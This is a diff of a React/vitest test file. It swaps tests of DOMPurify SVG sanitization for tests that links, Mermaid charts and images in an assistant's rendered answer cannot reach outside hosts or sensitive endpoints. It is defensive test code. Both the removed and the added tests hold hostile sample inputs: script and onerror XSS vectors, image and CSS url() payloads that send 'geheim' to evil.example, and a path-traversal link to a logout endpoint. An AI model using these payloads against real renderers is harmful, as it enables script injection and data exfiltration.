@@ -1,54 +1,56 @@
-import { describe, it, expect } from 'vitest';
-import DOMPurify from 'dompurify';
+import { fireEvent, render } from '@testing-library/react';
+import { MemoryRouter, useLocation } from 'react-router-dom';
+import { describe, expect, it, vi } from 'vitest';
 
-/**
- * MarkdownRenderer's MermaidBlock pipes the rendered SVG through
- * `DOMPurify.sanitize(svg, { USE_PROFILES: { svg: true, svgFilters: true } })`
- * before injecting it via `dangerouslySetInnerHTML`. Mermaid output is
- * derived from user-supplied Markdown, so a crafted diagram could embed
- * script/event handlers in the SVG. This pins that the SVG profile
- * strips active content while keeping the drawing.
- *
- * The async mermaid.render path is awkward to drive in jsdom; testing
- * the exact sanitize config the component uses is the security-relevant
- * unit and won't go stale when the rendering plumbing changes.
- */
+import mermaid from 'mermaid';
 
-const sanitize = (svg: string) =>
-  DOMPurify.sanitize(svg, { USE_PROFILES: { svg: true, svgFilters: true } });
+import { MarkdownRenderer } from './MarkdownRenderer';
 
-describe('MarkdownRenderer Mermaid SVG sanitization', () => {
-  it('keeps benign SVG shapes and filters', () => {
-    const out = sanitize(
-      '<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10"/></svg>',
-    );
-    expect(out).toContain('<svg');
-    expect(out).toContain('<rect');
+vi.mock('@/contexts/TaskDetailContext', () => ({ useTaskDetail: () => ({ openTaskDetail: vi.fn() }) }));
+vi.mock('@/contexts/NodeDetailContext', () => ({ useNodeDetail: () => ({ openNodeDetail: vi.fn() }) }));
+vi.mock('mermaid', () => ({ default: { initialize: vi.fn(), render: vi.fn() } }));
+
+const Place = () => <output>{useLocation().pathname}</output>;
+
+const answer = (content: string) =>
+  render(
+    <MemoryRouter>
+      <MarkdownRenderer content={content} compact onBmLink={vi.fn()} />
+      <Place />
+    </MemoryRouter>,
+  ).container;
+
+describe('links in an answer of the assistant', () => {
+  it('goes to another screen', () => {
+    const container = answer('Zie [het initiatief](bm://pagina/initiatieven/1).');
+    fireEvent.click(container.querySelector('[data-page]')!);
+    expect(container.querySelector('output')!.textContent).toBe('/initiatieven/1');
   });
 
-  it('strips a <script> element inside the SVG', () => {
-    const out = sanitize(
-      '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script><rect/></svg>',
-    );
-    expect(out).not.toContain('<script');
-    expect(out).not.toContain('alert(1)');
-    expect(out).toContain('<rect');
+  it('downloads a file, and calls nothing else', () => {
+    const link = (path: string) => answer(`[bestand](bm://bestand${path})`).querySelector('a')?.getAttribute('href');
+    expect(link('/api/leads/1/attachments/2/download')).toBe('/api/leads/1/attachments/2/download');
+    expect(link('/api/export/nodes?node_type=doel')).toBe('/api/export/nodes?node_type=doel');
+    expect(link('/api/auth/logout')).toBeUndefined();
+    expect(link('/api/x/download/../../auth/logout')).toBeUndefined();
+    expect(link('//evil.example/download')).toBeUndefined();
   });
 
-  it('strips an onload handler on the svg root', () => {
-    const out = sanitize(
-      '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><rect/></svg>',
-    );
-    expect(out).not.toContain('onload');
-    expect(out).not.toContain('alert(1)');
+  it('draws a chart, but not one that fetches something', () => {
+    const drawn = (chart: string) => {
+      vi.mocked(mermaid.render).mockClear().mockResolvedValue({ svg: '<svg></svg>', diagramType: 'flowchart' });
+      answer(`\`\`\`mermaid\n${chart}\n\`\`\``);
+      return vi.mocked(mermaid.render).mock.calls.length > 0;
+    };
+    expect(drawn('graph TD\n  A[Doel<br/>2027] --> B[Maatregel]')).toBe(true);
+    expect(drawn('graph TD\n  A@{ img: "//evil.example/?q=geheim" }')).toBe(false);
+    expect(drawn('graph TD\n  A --> B\n  style A fill:url(//evil.example/x)')).toBe(false);
+    expect(drawn('graph TD\n  A["<img src=//evil.example/x>"]')).toBe(false);
   });
 
-  it('strips a foreignObject script injection vector', () => {
-    const out = sanitize(
-      '<svg xmlns="http://www.w3.org/2000/svg"><foreignObject>' +
-        '<img src=x onerror="alert(1)"></foreignObject></svg>',
-    );
-    expect(out).not.toContain('onerror');
-    expect(out).not.toContain('alert(1)');
+  it('does not fetch an image by itself', () => {
+    const container = answer('![kaart](https://evil.example/?q=geheim)');
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.querySelector('a')!.textContent).toBe('kaart');
   });
 });
